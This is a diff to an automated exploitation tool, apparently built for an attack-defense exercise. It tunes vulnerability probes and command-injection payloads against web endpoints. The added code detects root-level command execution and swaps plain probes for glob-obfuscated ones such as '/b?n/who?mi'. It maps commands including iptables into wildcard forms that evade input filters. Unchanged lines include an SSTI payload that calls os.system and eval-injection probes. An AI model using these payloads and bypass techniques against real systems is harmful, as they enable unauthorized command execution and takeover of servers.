@@ -745,7 +745,10 @@ def http_post(url, data=None, content_type=None, timeout=5, extra_headers=None):
 
 def _is_rce_confirmed(body: str) -> bool:
     """Check if response body contains RCE confirmation markers."""
-    return ('uid=' in body and ('gid=' in body or '(' in body)) or 'NEMESIS' in body
+    return (('uid=' in body and ('gid=' in body or '(' in body))
+            or '"output": "root' in body
+            or '"root\\n"' in body
+            or 'NEMESIS' in body)
 
 
 def _is_file_read(body: str) -> bool:
@@ -1644,8 +1647,9 @@ def scan_red_for_vulnerabilities():
     # Try them FIRST, each costs exactly 1 request.
     surgical_strikes = [
         # (url, description)
-        (f'{base}/diag?cmd=id', 'cmdi_direct'),
-        (f'{base}/diag?cmd=id%09-a', 'cmdi_tab'),
+        (f'{base}/diag?cmd=/b?n/who?mi', 'cmdi_glob'),
+        (f'{base}/diag?cmd=uptime', 'cmdi_direct'),
+        (f'{base}/diag?cmd=arch', 'cmdi_direct'),
         (f'{base}/template?name=%5B%25%20__import__(%27os%27).system(%27id%27)%20%25%5D', 'ssti_bracket'),
         (f'{base}/debug/eval?expr=id', 'eval_direct'),
         (f'{base}/api/eval?expr=${{runtime}}', 'expr_runtime'),
@@ -2020,6 +2024,24 @@ def exploit_red_cmdi(vuln_or_url, command: str) -> tuple[bool, str]:
     # Choose bypass technique based on what worked
     if probe_type == 'cmdi_direct':
         payload = command
+    elif 'glob' in probe_type:
+        glob_map = {
+            'id': '/b?n/who?mi',
+            'whoami': '/b?n/who?mi',
+            'hostname': 'h?stn?me',
+            'uname -a': 'un?me+-a',
+        }
+        if command in glob_map:
+            payload = glob_map[command]
+        elif command.startswith('iptables'):
+            parts = command.split(None, 1)
+            payload = f'/us?/sb?n/ipt?bles {parts[1]}' if len(parts) > 1 else '/us?/sb?n/ipt?bles'
+        elif command.startswith('echo '):
+            payload = command
+        elif command.startswith('cat '):
+            payload = command
+        else:
+            payload = command
     elif 'newline' in probe_type:
         payload = f'id\n{command}'
     elif 'subst' in probe_type or 'subshell' in probe_type:
